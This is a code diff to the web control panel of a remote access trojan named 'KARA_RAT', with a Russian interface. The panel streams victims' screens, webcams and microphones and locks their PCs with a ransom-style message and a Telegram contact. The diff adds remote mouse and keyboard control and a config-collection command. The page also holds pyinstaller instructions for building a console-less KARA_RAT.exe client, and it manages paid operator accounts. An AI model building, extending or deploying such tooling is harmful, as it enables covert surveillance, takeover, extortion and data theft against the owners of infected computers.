@@ -30,6 +30,7 @@ body{font-family:var(--font);font-size:12px;color:var(--text);background:#0a0e17
 .center-toolbar{min-height:48px;display:flex;align-items:center;padding:8px 16px;gap:8px;border-radius:12px 12px 0 0;border-bottom:1px solid var(--border);flex-wrap:wrap;}
 .viewer{flex:1;position:relative;display:flex;align-items:center;justify-content:center;background:rgba(0,0,0,0.7);border-radius:0 0 12px 12px;border:1px solid var(--border);overflow:hidden;}
 .viewer img,.viewer canvas{max-width:100%;max-height:100%;object-fit:contain;}
+#screenCanvas.remote-enabled{cursor:crosshair;}
 .no-signal{text-align:center;font-family:var(--font-mono);color:var(--text-muted);font-size:14px;line-height:1.8;letter-spacing:2px;animation:pulse 2s infinite;}
 @keyframes pulse{0%,100%{opacity:0.5;}50%{opacity:1;}}
 .sidebar-right{width:320px;display:flex;flex-direction:column;flex-shrink:0;border-radius:12px;}
@@ -66,34 +67,27 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
 .garland{position:absolute;top:0;left:0;width:100%;height:3px;background:linear-gradient(90deg,#ff0000,#ffa500,#ffff00,#00ff00,#00ffff,#0000ff,#ff00ff,#ff0000);background-size:200% 100%;animation:colorFlow 3s linear infinite;box-shadow:0 0 10px rgba(255,255,255,0.5);z-index:999;}
 @keyframes colorFlow{0%{background-position:0% 50%;}100%{background-position:200% 50%;}}
 
-/* ===== МОБИЛЬНАЯ АДАПТАЦИЯ ===== */
 @media (max-width: 1024px) {
   .sidebar-left, .sidebar-right { display: none; }
   .main-container { padding: 8px; gap: 8px; }
   .center-toolbar { flex-wrap: nowrap; overflow-x: auto; padding: 8px; -webkit-overflow-scrolling: touch; scrollbar-width: none; }
   .center-toolbar::-webkit-scrollbar { display: none; }
   .btn-sm { white-space: nowrap; }
-  
   .win { top: 10px !important; left: 10px !important; width: calc(100% - 20px) !important; height: calc(100% - 20px) !important; border-radius: 12px; z-index: 9999 !important; }
   .win.maximized { top: 0 !important; left: 0 !important; width: 100% !important; height: 100% !important; border-radius: 0; z-index: 10000 !important; }
   .win-body { padding: 12px; }
-  
   .listbox-wrap { overflow-x: auto !important; }
   .xp-table { min-width: 500px; }
-  
   .topbar { padding: 0 10px; gap: 10px; overflow-x: auto; scrollbar-width: none; }
   .topbar::-webkit-scrollbar { display: none; }
   .nav-links { overflow-x: auto; white-space: nowrap; padding-bottom: 4px; }
   .nav-link { padding: 6px 8px; font-size: 11px; }
-  
   .tb { width: 32px; height: 32px; font-size: 20px; }
   .titlebar { height: 48px; }
   .t-text { font-size: 13px; }
-  
   input, select, textarea { font-size: 16px !important; padding: 12px !important; }
   .xp-btn { padding: 12px 20px; font-size: 14px; }
   fieldset label { font-size: 14px; }
-  
   .xp-modal .xp-dialog { width: 90%; min-width: auto !important; }
   .mobile-menu-btn { display: inline-flex !important; }
 }
@@ -157,7 +151,7 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
 
   <div class="center-area">
     <div class="center-toolbar glass">
-      <button class="btn-sm active" id="btn-admin" onclick="toggleBtn(this, 'admin')">Управление ВКЛ</button>
+      <button class="btn-sm" id="btn-remote-input" onclick="toggleRemoteInput(this)">🖱️⌨️ Ввод ВЫКЛ</button>
       <button class="btn-sm" id="micBtn" onclick="toggleMic(this)">🎤 Слушать ВЫКЛ</button>
       <button class="btn-sm" id="voiceBtn" onclick="toggleVoice(this)">🎙️ Говорить ВЫКЛ</button>
       <button class="btn-sm" id="btn-sound" onclick="toggleBtn(this, 'sound')">🔊 Звук ПК ВЫКЛ</button>
@@ -173,11 +167,8 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
         <div>НЕТ СИГНАЛА</div>
         <div style="font-size:11px; margin-top:8px;">ПК не выбран</div>
       </div>
-      
-      <!-- Тут мы будем рисовать картинку и курсор поверх нее -->
-      <canvas id="screenCanvas" style="display:none; max-width:100%; max-height:100%; object-fit:contain;"></canvas>
-      
-      <!-- Скрытый инпут для клавиатуры -->
+
+      <canvas id="screenCanvas" tabindex="0" style="display:none; max-width:100%; max-height:100%; object-fit:contain; outline:none;"></canvas>
       <input type="text" id="hiddenKeyboardInput" style="position:absolute; top:0; left:0; width:1px; height:1px; opacity:0; pointer-events:none;" autocomplete="off">
     </div>
   </div>
@@ -256,7 +247,7 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
         <label>Install: <select><option>Random</option></select></label>
       </fieldset>
     </div>
-    
+
     <div style="padding:0 16px 16px 16px;">
       <div class="effect-card" style="border-color: var(--gold); background: rgba(251, 191, 36, 0.05);">
         <div class="effect-title" style="color:var(--gold);">Как скомпилировать .py в .exe</div>
@@ -264,20 +255,16 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
           1. Скачай файл <b>client.py</b> (нажми кнопку ниже).<br>
           2. Открой CMD (Win+R -> cmd).<br>
           3. Установи библиотеки (если еще нет):<br>
-          
           <div style="display:flex; gap:8px; align-items:center; margin:6px 0;">
             <div class="log-panel" style="flex:1; padding:8px; color:#fff; font-size:11px;">pip install pyinstaller websockets opencv-python numpy mss sounddevice psutil pynput pygame pillow pywin32 pycaw comtypes scipy keyboard</div>
             <button class="xp-btn" onclick="navigator.clipboard.writeText('pip install pyinstaller websockets opencv-python numpy mss sounddevice psutil pynput pygame pillow pywin32 pycaw comtypes scipy keyboard'); alert('Скопировано!');" style="padding:8px 12px;">Копировать</button>
           </div>
-
           4. Перейди в папку с файлом: <code style="background:#000; padding:2px 4px; color:#fff;">cd C:\путь\до\папки</code><br>
           5. Введи команду сборки:<br>
-          
           <div style="display:flex; gap:8px; align-items:center; margin:6px 0;">
             <div class="log-panel" style="flex:1; padding:8px; color:#fff; font-size:11px;">pyinstaller --noconfirm --onefile --noconsole --collect-all cv2 --collect-all numpy --collect-all mss --collect-all websockets --collect-all sounddevice --collect-all pycaw --collect-all PIL --collect-all scipy --hidden-import=tkinter --hidden-import=keyboard --name "KARA_RAT" client.py</div>
             <button class="xp-btn" onclick="navigator.clipboard.writeText('pyinstaller --noconfirm --onefile --noconsole --collect-all cv2 --collect-all numpy --collect-all mss --collect-all websockets --collect-all sounddevice --collect-all pycaw --collect-all PIL --collect-all scipy --hidden-import=tkinter --hidden-import=keyboard --name &quot;KARA_RAT&quot; client.py'); alert('Скопировано!');" style="padding:8px 12px;">Копировать</button>
           </div>
-
           6. Готовый .exe файл появится в папке <b>dist</b>.
         </div>
       </div>
@@ -301,13 +288,10 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
       <p class="effect-desc">Блокирует экран жертвы с анимацией черепа.</p>
       <label style="margin-top:12px;">Текст для жертвы</label>
       <textarea id="lock_text" style="width:100%; height:120px; background:rgba(0,0,0,0.5); color:#fff; border:1px solid var(--border); padding:12px; font-family:var(--font-mono); resize:vertical; border-radius:6px; outline:none; margin-bottom:12px;">[ СИСТЕМА ЗАБЛОКИРОВАНА ]</textarea>
-      
       <label>Пароль для разблокировки</label>
       <input type="text" id="lock_pass" class="xp-inp" value="123" style="margin-bottom:12px; padding:10px; width:100%; background:rgba(0,0,0,0.5); border:1px solid var(--border); border-radius:6px; color:#fff;">
-
       <label>Telegram (для связи)</label>
       <input type="text" id="lock_tg" class="xp-inp" value="@KARA_Lock" style="margin-bottom:12px; padding:10px; width:100%; background:rgba(0,0,0,0.5); border:1px solid var(--border); border-radius:6px; color:#fff;">
-
       <div style="display:flex;gap:12px;">
         <button class="xp-btn danger" onclick="sendLocker()">Заблокировать</button>
         <button class="xp-btn" onclick="sendCmd('unlock_pc')">Разблокировать</button>
@@ -370,11 +354,12 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
   </div>
   <div class="win-body" style="overflow-y:auto;">
     <fieldset>
-      <legend>Информация о ПК</legend>
+      <legend>Информация и диагностика ПК</legend>
       <div class="log-panel" style="height:150px;" id="sysLog">&gt; Нажми кнопку ниже...</div>
       <div style="display:flex; gap:8px; flex-wrap:wrap; margin-top:12px;">
         <button class="xp-btn xp-primary" style="flex:1" onclick="sendCmd('sys_system')">Система</button>
         <button class="xp-btn xp-primary" style="flex:1" onclick="sendCmd('sys_cpu')">CPU / RAM</button>
+        <button class="xp-btn" style="flex:1" onclick="sendCmd('collect_diag')">Архив конфигов</button>
       </div>
     </fieldset>
   </div>
@@ -509,7 +494,7 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
   </div>
 </div>
 
-<!-- МОДАЛКА ШАРИНГА -->
+<!-- МОДАЛКИ -->
 <div id="shareModal" class="xp-modal" style="display:none; position:fixed; inset:0; background:rgba(0,0,0,0.8); z-index:5000; align-items:center; justify-content:center;">
   <div class="xp-dialog" style="background:var(--panel); border:1px solid var(--border); border-radius:12px; min-width:350px; box-shadow:0 20px 60px rgba(0,0,0,0.9);">
     <div class="titlebar" style="border-radius:12px 12px 0 0;"><span class="t-text">Поделиться ПК</span><div class="t-btns"><button class="tb tb-x" onclick="closeShareModal()">×</button></div></div>
@@ -562,18 +547,176 @@ var selectedProcPid = null;
 var lastFrameTime = 0, frameCount = 0, currentFps = 0;
 window.__micNextTime = 0;
 
-// КУРСОР
+// ПЕРЕКЛЮЧАТЕЛЬ УПРАВЛЕНИЯ МЫШЬЮ И КЛАВИАТУРОЙ (ПО УМОЛЧАНИЮ ВЫКЛ)
+var remoteInputEnabled = false;
 var cursorX = 0, cursorY = 0;
+var lastNormX = 0, lastNormY = 0;
+var lastMoveSent = 0;
 var screenCanvas = null;
 var screenCtx = null;
-var lastBmp = null;
+var pendingBitmap = null;
+var rafScheduled = false;
+
+window.toggleRemoteInput = function(btn) {
+  remoteInputEnabled = !remoteInputEnabled;
+  var canvas = $('screenCanvas');
+  var hidInput = $('hiddenKeyboardInput');
+  if (btn) {
+    if (remoteInputEnabled) {
+      btn.classList.add('active');
+      btn.innerText = '🖱️⌨️ Ввод ВКЛ';
+    } else {
+      btn.classList.remove('active');
+      btn.innerText = '🖱️⌨️ Ввод ВЫКЛ';
+    }
+  }
+  if (canvas) {
+    if (remoteInputEnabled) {
+      canvas.classList.add('remote-enabled');
+      canvas.focus();
+      if (hidInput) hidInput.focus();
+    } else {
+      canvas.classList.remove('remote-enabled');
+    }
+  }
+};
+
+function mapKeyName(e) {
+  var specialMap = {
+    'Enter': 'enter',
+    'Backspace': 'backspace',
+    'Tab': 'tab',
+    'Escape': 'esc',
+    ' ': 'space',
+    'Spacebar': 'space',
+    'ArrowUp': 'up',
+    'ArrowDown': 'down',
+    'ArrowLeft': 'left',
+    'ArrowRight': 'right',
+    'Delete': 'delete',
+    'Insert': 'insert',
+    'Home': 'home',
+    'End': 'end',
+    'PageUp': 'page up',
+    'PageDown': 'page down',
+    'Control': 'ctrl',
+    'Alt': 'alt',
+    'Shift': 'shift'
+  };
+  if (specialMap[e.key] !== undefined) return specialMap[e.key];
+  if (e.key && e.key.length === 1) return e.key.toLowerCase();
+  return null;
+}
+
+function sendRemoteKey(e) {
+  if (!remoteInputEnabled || !currentClient) return;
+  if (e.target && (e.target.tagName === 'INPUT' || e.target.tagName === 'TEXTAREA') && e.target.id !== 'hiddenKeyboardInput') {
+    return;
+  }
+  var k = mapKeyName(e);
+  if (!k) return;
+  e.preventDefault();
+  wsSend({
+    action: 'keyboard',
+    client_id: currentClient,
+    keyboard: { key: k }
+  });
+}
+
+document.addEventListener('keydown', sendRemoteKey);
+
+function getNormalizedCoords(e, canvas) {
+  var rect = canvas.getBoundingClientRect();
+  var nx = Math.max(0, Math.min(1, (e.clientX - rect.left) / Math.max(1, rect.width)));
+  var ny = Math.max(0, Math.min(1, (e.clientY - rect.top) / Math.max(1, rect.height)));
+  return {
+    nx: Number(nx.toFixed(4)),
+    ny: Number(ny.toFixed(4)),
+    cx: Math.round(nx * canvas.width),
+    cy: Math.round(ny * canvas.height)
+  };
+}
+
+function initCanvasInputListeners(canvas) {
+  canvas.addEventListener('mousemove', function(e) {
+    if (!currentClient) return;
+    var pt = getNormalizedCoords(e, canvas);
+    cursorX = pt.cx;
+    cursorY = pt.cy;
+    lastNormX = pt.nx;
+    lastNormY = pt.ny;
+
+    if (remoteInputEnabled) {
+      var now = performance.now();
+      if (now - lastMoveSent >= 25) {
+        lastMoveSent = now;
+        wsSend({
+          action: 'mouse',
+          client_id: currentClient,
+          mouse: { action: 'move', nx: pt.nx, ny: pt.ny }
+        });
+      }
+    }
+
+    if (pendingBitmap && !rafScheduled) {
+      rafScheduled = true;
+      requestAnimationFrame(renderCanvasFrame);
+    }
+  });
+
+  canvas.addEventListener('mousedown', function(e) {
+    if (!remoteInputEnabled || !currentClient) return;
+    e.preventDefault();
+    var hid = $('hiddenKeyboardInput');
+    if (hid) hid.focus();
+    var pt = getNormalizedCoords(e, canvas);
+    cursorX = pt.cx;
+    cursorY = pt.cy;
+    var btn = e.button === 2 ? 'right' : (e.button === 1 ? 'middle' : 'left');
+    wsSend({
+      action: 'mouse',
+      client_id: currentClient,
+      mouse: { action: 'click', nx: pt.nx, ny: pt.ny, button: btn }
+    });
+  });
+
+  canvas.addEventListener('contextmenu', function(e) {
+    if (remoteInputEnabled) e.preventDefault();
+  });
+
+  canvas.addEventListener('wheel', function(e) {
+    if (!remoteInputEnabled || !currentClient) return;
+    e.preventDefault();
+    var delta = e.deltaY > 0 ? -120 : 120;
+    wsSend({
+      action: 'mouse',
+      client_id: currentClient,
+      mouse: { action: 'scroll', nx: lastNormX, ny: lastNormY, delta: delta }
+    });
+  }, { passive: false });
+}
+
+function renderCanvasFrame() {
+  rafScheduled = false;
+  if (!screenCanvas || !screenCtx || !pendingBitmap) return;
+  if (screenCanvas.width !== pendingBitmap.width || screenCanvas.height !== pendingBitmap.height) {
+    screenCanvas.width = pendingBitmap.width;
+    screenCanvas.height = pendingBitmap.height;
+  }
+  screenCtx.drawImage(pendingBitmap, 0, 0);
+  if (remoteInputEnabled) {
+    drawCursor();
+  }
+  screenCanvas.style.display = 'block';
+  var ns = $('noSignal');
+  if (ns) ns.style.display = 'none';
+}
 
 function bringToFront(win){ win.style.zIndex = ++zTop; }
 
 window.openWindow = function(name){
   var sidebar = document.querySelector('.sidebar-left');
   if (sidebar && sidebar.style.display === 'flex') sidebar.style.display = '';
-
   if ((name === 'admin_panel' || name === 'keys') && meRole !== 'admin') { alert('Доступ запрещён'); return; }
   var win = $('win-' + name);
   if (!win) return;
@@ -596,30 +739,30 @@ window.setSideActive = function(el){
 };
 
 window.toggleMobileMenu = function() {
-    var sidebar = document.querySelector('.sidebar-left');
-    if (!sidebar) return;
-    if (sidebar.style.display === 'flex') {
-        sidebar.style.display = '';
-    } else {
-        sidebar.style.display = 'flex';
-        sidebar.style.position = 'fixed';
-        sidebar.style.top = '48px';
-        sidebar.style.left = '0';
-        sidebar.style.bottom = '0';
-        sidebar.style.zIndex = '9999';
-        sidebar.style.width = '260px';
-        sidebar.style.background = 'var(--panel)';
-        sidebar.style.borderRight = '1px solid var(--border)';
-        sidebar.style.boxShadow = '0 0 30px rgba(0,0,0,0.8)';
-        setTimeout(function(){ document.addEventListener('click', closeMobileMenuOnce); }, 100);
-    }
+  var sidebar = document.querySelector('.sidebar-left');
+  if (!sidebar) return;
+  if (sidebar.style.display === 'flex') {
+    sidebar.style.display = '';
+  } else {
+    sidebar.style.display = 'flex';
+    sidebar.style.position = 'fixed';
+    sidebar.style.top = '48px';
+    sidebar.style.left = '0';
+    sidebar.style.bottom = '0';
+    sidebar.style.zIndex = '9999';
+    sidebar.style.width = '260px';
+    sidebar.style.background = 'var(--panel)';
+    sidebar.style.borderRight = '1px solid var(--border)';
+    sidebar.style.boxShadow = '0 0 30px rgba(0,0,0,0.8)';
+    setTimeout(function(){ document.addEventListener('click', closeMobileMenuOnce); }, 100);
+  }
 };
 function closeMobileMenuOnce(e) {
-    var sidebar = document.querySelector('.sidebar-left');
-    if (sidebar && !sidebar.contains(e.target) && e.target.className !== 'mobile-menu-btn' && !e.target.closest('.mobile-menu-btn')) {
-        sidebar.style.display = '';
-        document.removeEventListener('click', closeMobileMenuOnce);
-    }
+  var sidebar = document.querySelector('.sidebar-left');
+  if (sidebar && !sidebar.contains(e.target) && e.target.className !== 'mobile-menu-btn' && !e.target.closest('.mobile-menu-btn')) {
+    sidebar.style.display = '';
+    document.removeEventListener('click', closeMobileMenuOnce);
+  }
 }
 
 var dragWin = null, dragX = 0, dragY = 0;
@@ -648,14 +791,14 @@ document.querySelectorAll('.win').forEach(function(win){
   var c = tb.querySelector('[data-close]');
   var m = tb.querySelector('[data-min]');
   var x = tb.querySelector('[data-max]');
-  if (c) c.onclick = function(e){ 
-      e.stopPropagation(); 
-      window.closeWindow(name); 
-      if (name === 'cam') {
-          wsSend({ action:'command', client_id:currentClient, cmd:'webcam_off' });
-          var btnCam = $('btn-cam');
-          if (btnCam) { btnCam.classList.remove('active'); btnCam.innerText = '📷 Камера'; }
-      }
+  if (c) c.onclick = function(e){
+    e.stopPropagation();
+    window.closeWindow(name);
+    if (name === 'cam') {
+      wsSend({ action:'command', client_id:currentClient, cmd:'webcam_off' });
+      var btnCam = $('btn-cam');
+      if (btnCam) { btnCam.classList.remove('active'); btnCam.innerText = '📷 Камера'; }
+    }
   };
   if (m) m.onclick = function(e){ e.stopPropagation(); win.classList.add('minimized'); };
   if (x) x.onclick = function(e){ e.stopPropagation(); win.classList.toggle('maximized'); };
@@ -714,9 +857,7 @@ function connectWs(){
   try {
     var proto = location.protocol === 'https:' ? 'wss:' : 'ws:';
     ws = new WebSocket(proto + '//' + location.host + '/ws/admin');
-    
-    ws.binaryType = 'blob'; 
-    
+    ws.binaryType = 'blob';
     ws.onopen = function(){ if (status) { status.innerText = 'Online'; status.style.color = 'var(--green)'; } };
     ws.onclose = function(){ if (status) { status.innerText = 'Offline'; status.style.color = 'var(--red)'; } setTimeout(connectWs, 3000); };
     ws.onmessage = function(e){
@@ -750,54 +891,25 @@ function handleBin(ab){
 
   if (head.indexOf('SCREEN:') === 0) {
     var blob = new Blob([ab.slice(7)], {type:'image/jpeg'});
-    
     screenCanvas = $('screenCanvas');
     if (!screenCanvas) return;
-    
+
     if (!screenCtx) {
-        screenCtx = screenCanvas.getContext('2d');
-        // Добавляем слушатели мыши на холст
-        screenCanvas.addEventListener('mousemove', function(e) {
-            if (!currentClient) return;
-            var rect = screenCanvas.getBoundingClientRect();
-            cursorX = Math.round((e.clientX - rect.left) / rect.width * screenCanvas.width);
-            cursorY = Math.round((e.clientY - rect.top) / rect.height * screenCanvas.height);
-            if (lastBmp) {
-                screenCtx.drawImage(lastBmp, 0, 0);
-                drawCursor();
-            }
-        });
-        screenCanvas.addEventListener('mousedown', function(e) {
-            if (!currentClient) return;
-            e.preventDefault();
-            $('hiddenKeyboardInput').focus();
-            var rect = screenCanvas.getBoundingClientRect();
-            var x = Math.round((e.clientX - rect.left) / rect.width * screenCanvas.width);
-            var y = Math.round((e.clientY - rect.top) / rect.height * screenCanvas.height);
-            var btn = e.button === 2 ? 'right' : 'left';
-            wsSend({ action: 'mouse', client_id: currentClient, mouse: { action: 'click', x: x, y: y, button: btn } });
-        });
-        screenCanvas.addEventListener('contextmenu', function(e) { e.preventDefault(); });
-        screenCanvas.addEventListener('wheel', function(e) {
-            if (!currentClient) return;
-            e.preventDefault();
-            var scroll = e.deltaY > 0 ? -1 : 1;
-            wsSend({ action: 'mouse', client_id: currentClient, mouse: { action: 'scroll', button: scroll } });
-        }, { passive: false });
+      screenCtx = screenCanvas.getContext('2d');
+      initCanvasInputListeners(screenCanvas);
     }
 
     if (window.createImageBitmap) {
       createImageBitmap(blob).then(function(bmp){
-        lastBmp = bmp;
-        if (screenCanvas.width !== bmp.width) { screenCanvas.width = bmp.width; screenCanvas.height = bmp.height; }
-        screenCtx.drawImage(bmp, 0, 0);
-        drawCursor();
-        
-        screenCanvas.style.display = 'block';
-        var ns = $('noSignal'); if (ns) ns.style.display = 'none';
+        if (pendingBitmap && pendingBitmap.close) pendingBitmap.close();
+        pendingBitmap = bmp;
+        if (!rafScheduled) {
+          rafScheduled = true;
+          requestAnimationFrame(renderCanvasFrame);
+        }
       }).catch(function(){});
     }
-    
+
     frameCount++; updateFpsDisplay();
     return;
   }
@@ -842,22 +954,21 @@ function handleBin(ab){
 }
 
 function drawCursor() {
-    if (!screenCtx) return;
-    screenCtx.beginPath();
-    // Рисуем стрелочку
-    screenCtx.moveTo(cursorX, cursorY);
-    screenCtx.lineTo(cursorX, cursorY + 18);
-    screenCtx.lineTo(cursorX + 5, cursorY + 13);
-    screenCtx.lineTo(cursorX + 12, cursorY + 20);
-    screenCtx.lineTo(cursorX + 15, cursorY + 17);
-    screenCtx.lineTo(cursorX + 8, cursorY + 10);
-    screenCtx.lineTo(cursorX + 13, cursorY + 10);
-    screenCtx.closePath();
-    screenCtx.fillStyle = '#fff';
-    screenCtx.fill();
-    screenCtx.strokeStyle = '#000';
-    screenCtx.lineWidth = 1;
-    screenCtx.stroke();
+  if (!screenCtx) return;
+  screenCtx.beginPath();
+  screenCtx.moveTo(cursorX, cursorY);
+  screenCtx.lineTo(cursorX, cursorY + 18);
+  screenCtx.lineTo(cursorX + 5, cursorY + 13);
+  screenCtx.lineTo(cursorX + 12, cursorY + 20);
+  screenCtx.lineTo(cursorX + 15, cursorY + 17);
+  screenCtx.lineTo(cursorX + 8, cursorY + 10);
+  screenCtx.lineTo(cursorX + 13, cursorY + 10);
+  screenCtx.closePath();
+  screenCtx.fillStyle = '#fff';
+  screenCtx.fill();
+  screenCtx.strokeStyle = '#000';
+  screenCtx.lineWidth = 1;
+  screenCtx.stroke();
 }
 
 function handleMsg(msg){
@@ -932,7 +1043,7 @@ window.toggleCam = function(btn) {
 
 window.startStream = function(){
   if (!currentClient) return;
-  wsSend({ action:'command', client_id:currentClient, cmd:'stream 30 85 1920' });
+  wsSend({ action:'command', client_id:currentClient, cmd:'stream 24 62 1280' });
 };
 window.stopStream = function(){
   if (!currentClient) return;
@@ -943,7 +1054,6 @@ window.toggleMic = function(btn){
   if (!audioCtx) {
     try {
       audioCtx = new (window.AudioContext || window.webkitAudioContext)({ latencyHint: 'interactive', sampleRate: 44100 });
-      console.log('[MIC] AudioContext sampleRate =', audioCtx.sampleRate);
     } catch(e){ console.error('AudioContext error', e); return; }
   }
   if (isMicPlaying) {
@@ -957,7 +1067,6 @@ window.toggleMic = function(btn){
     window.__micNextTime = 0;
     wsSend({ action:'command', client_id:currentClient, cmd:'start_mic' });
     if (btn) { btn.classList.add('active'); btn.innerText = '🎤 Слушать ВКЛ'; }
-    console.log('[MIC] started, waiting for chunks...');
   }
 };
 
@@ -973,12 +1082,10 @@ window.toggleVoice = async function(btn) {
     try {
       voiceStream = await navigator.mediaDevices.getUserMedia({ audio: true });
       wsSend({ action:'command', client_id:currentClient, cmd:'start_voice' });
-      
       const audioCtxSend = new (window.AudioContext || window.webkitAudioContext)();
       const source = audioCtxSend.createMediaStreamSource(voiceStream);
       const bufferSize = 4096;
       voiceProcessor = audioCtxSend.createScriptProcessor(bufferSize, 1, 1);
-      
       voiceProcessor.onaudioprocess = function(e) {
         if (!isVoiceSpeaking || !ws || ws.readyState !== WebSocket.OPEN) return;
         const inputData = e.inputBuffer.getChannelData(0);
@@ -989,14 +1096,12 @@ window.toggleVoice = async function(btn) {
         }
         const buffer = new Uint8Array(pcm16.buffer);
         const payload = new Uint8Array(6 + buffer.length);
-        payload.set([86, 79, 73, 67, 69, 58]); // "VOICE:"
+        payload.set([86, 79, 73, 67, 69, 58]);
         payload.set(buffer, 6);
         ws.send(payload);
       };
-      
       source.connect(voiceProcessor);
       voiceProcessor.connect(audioCtxSend.destination);
-      
       isVoiceSpeaking = true;
       if (btn) { btn.classList.add('active'); btn.innerText = '🎙️ Говорить ВКЛ'; }
     } catch(e) { alert('Не удалось получить доступ к микрофону: ' + e.message); }
@@ -1042,23 +1147,23 @@ function renderClients(clients){
     var tdName = document.createElement('td'); tdName.style.padding = '10px'; tdName.textContent = c.name || '?';
     var tdOwner = document.createElement('td'); tdOwner.style.padding = '10px'; tdOwner.style.color = 'var(--accent)'; tdOwner.textContent = c.owner || 'Unknown';
     var tdStat = document.createElement('td'); tdStat.style.padding = '10px'; tdStat.innerHTML = '<span style="color:var(--green); font-weight:bold; font-size:10px; background:rgba(74,208,74,0.1); padding:4px 8px; border-radius:12px; border:1px solid rgba(74,208,74,0.3);">online</span>';
-    
+
     var tdAct = document.createElement('td'); tdAct.style.padding = '10px';
     var kill = document.createElement('button');
     kill.className = 'xp-btn danger'; kill.style.cssText = 'padding:4px 8px; font-size:10px; margin-right:4px;'; kill.textContent = 'Kill';
     kill.onclick = function(e){ e.stopPropagation(); wsSend({ action:'command', client_id:c.id, cmd:'kill_client' }); };
-    
+
     var shareBtn = document.createElement('button');
     shareBtn.className = 'xp-btn xp-primary'; shareBtn.style.cssText = 'padding:4px 8px; font-size:10px;'; shareBtn.textContent = 'Share';
-    shareBtn.onclick = function(e){ 
-      e.stopPropagation(); 
+    shareBtn.onclick = function(e){
+      e.stopPropagation();
       window.shareClientId = c.id;
       openShareModal();
     };
-    
+
     tdAct.appendChild(kill);
     if (c.owner === meUsername) tdAct.appendChild(shareBtn);
-    
+
     tr.appendChild(tdName); tr.appendChild(tdOwner); tr.appendChild(tdStat); tr.appendChild(tdAct);
     tbody.appendChild(tr);
 
@@ -1087,7 +1192,7 @@ window.selectClient = function(id, name){
   currentClient = id;
   setText('targetName', name || id);
   setText('comp_target', name || id);
-  
+
   var canvasEl = $('screenCanvas');
   if (canvasEl) {
     var cctx = canvasEl.getContext('2d');
@@ -1146,14 +1251,13 @@ window.createBuild = function(){
 };
 
 function loadAdminUsers(){
-  var tbody = $('adminUserBody'); 
+  var tbody = $('adminUserBody');
   if (!tbody) return;
   tbody.innerHTML = '<tr><td colspan="5" style="text-align:center; color:var(--text-muted); padding:20px;">Загрузка...</td></tr>';
-  
   fetch('/get_users', { cache: 'no-store' })
-    .then(function(r){ 
+    .then(function(r){
       if (!r.ok) return r.text().then(function(t){ throw new Error(r.status + ': ' + t); });
-      return r.json(); 
+      return r.json();
     })
     .then(function(data){
       tbody.innerHTML = '';
@@ -1165,35 +1269,30 @@ function loadAdminUsers(){
         var tr = document.createElement('tr');
         var expStr = u.expires_at ? new Date(u.expires_at).toLocaleString() : 'Lifetime';
         var statusStr = u.banned ? '<span style="color:var(--red)">Banned</span>' : '<span style="color:var(--green)">Active</span>';
-        
         tr.innerHTML = '<td style="padding:10px; border-bottom:1px solid rgba(255,255,255,0.05);">' + escapeHtml(u.username) + '</td>' +
                        '<td style="padding:10px; border-bottom:1px solid rgba(255,255,255,0.05);">' + escapeHtml(u.role||'') + '</td>' +
                        '<td style="padding:10px; border-bottom:1px solid rgba(255,255,255,0.05);">' + expStr + '</td>' +
                        '<td style="padding:10px; border-bottom:1px solid rgba(255,255,255,0.05);">' + statusStr + '</td>';
-        
-        var tdAct = document.createElement('td'); 
-        tdAct.style.padding = '10px'; 
+        var tdAct = document.createElement('td');
+        tdAct.style.padding = '10px';
         tdAct.style.borderBottom = '1px solid rgba(255,255,255,0.05)';
-        
         function mkBtn(label, action, amount, isDanger){
-          var b = document.createElement('button'); 
-          b.className = 'xp-btn ' + (isDanger ? 'danger' : ''); 
-          b.style.cssText = 'padding:4px 8px; font-size:10px; margin:2px;'; 
+          var b = document.createElement('button');
+          b.className = 'xp-btn ' + (isDanger ? 'danger' : '');
+          b.style.cssText = 'padding:4px 8px; font-size:10px; margin:2px;';
           b.textContent = label;
           b.onclick = function(){ adminAction(u.username, action, amount); };
           return b;
         }
-        
         tdAct.appendChild(mkBtn(u.banned ? 'Unban' : 'Ban', u.banned ? 'unban' : 'ban', 0, u.banned ? false : true));
         tdAct.appendChild(mkBtn('+30d', 'add_days', 30, false));
         tdAct.appendChild(mkBtn('-30d', 'remove_days', 30, true));
         tdAct.appendChild(mkBtn(u.role === 'admin' ? 'Demote' : 'Promote', u.role === 'admin' ? 'remove_admin' : 'make_admin', 0, false));
-        
-        tr.appendChild(tdAct); 
+        tr.appendChild(tdAct);
         tbody.appendChild(tr);
       });
     })
-    .catch(function(e){ 
+    .catch(function(e){
       tbody.innerHTML = '<tr><td colspan="5" style="text-align:center; color:var(--red); padding:20px;">Ошибка: ' + escapeHtml(e.message) + '</td></tr>';
     });
 }
@@ -1236,7 +1335,6 @@ window.submitShare = function() {
   var target = $('shareTargetName').value.trim();
   if (!target) return alert('Введи ник друга!');
   if (!window.shareClientId) return alert('Ошибка выбора ПК');
-  
   fetch('/share_client', {
     method: 'POST',
     headers: {'Content-Type':'application/json'},
@@ -1244,12 +1342,8 @@ window.submitShare = function() {
   })
   .then(r => r.json())
   .then(d => {
-    if (d.ok) {
-      alert('Успешно! ПК теперь виден пользователю ' + target);
-      closeShareModal();
-    } else {
-      alert('Ошибка: ' + (d.error || 'Не удалось поделиться'));
-    }
+    if (d.ok) { alert('Успешно! ПК теперь виден пользователю ' + target); closeShareModal(); }
+    else { alert('Ошибка: ' + (d.error || 'Не удалось поделиться')); }
   })
   .catch(() => alert('Сервер недоступен'));
 };
@@ -1346,7 +1440,6 @@ window.closeNewThreadModal = function(){ var m = $('newThreadModal'); if (m) m.s
     setText('pRole', meRole);
     setText('pSub', me.expires_at ? new Date(me.expires_at).toLocaleDateString() : 'Lifetime');
     setText('headerUsername', meUsername);
-    
     if (meRole === 'admin') {
       var admSec = $('admin-section'); if (admSec) admSec.style.display = 'block';
     }
